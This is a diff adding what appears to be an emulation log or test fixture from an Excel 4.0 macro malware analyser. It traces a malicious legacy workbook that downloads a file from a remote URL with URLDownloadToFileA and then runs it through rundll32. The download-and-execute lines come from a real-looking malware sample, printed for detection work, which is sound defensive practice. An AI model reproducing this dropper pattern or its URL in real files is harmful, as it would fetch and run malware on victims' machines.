@@ -1,0 +1,13 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Doc2!BS11
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Doc2!BS11
+XLM:BS12                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://mineiro.ch/casrtnoar/count.php","..\fikftkm.thj",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://mineiro.ch/casrtnoar/count.php","..\fikftkm.thj",0,0) -> 0 [PartialEvaluation]
+XLM:BS20                                         , HostAction        , EXEC("rundll32 ..\fikftkm.thj,StartW")
+XLM:BS20                                         , FullEvaluation    , false
+XLM:BS21                                         , FullEvaluation    , false
+XLM:BS22                                         , FullEvaluation    , false
+XLM:BS23                                         , FullEvaluation    , false
+XLM:BS24                                         , FullEvaluation    , false
+XLM:BS25                                         , FullEvaluation    , false
+XLM:BS31                                         , End               , HALT()
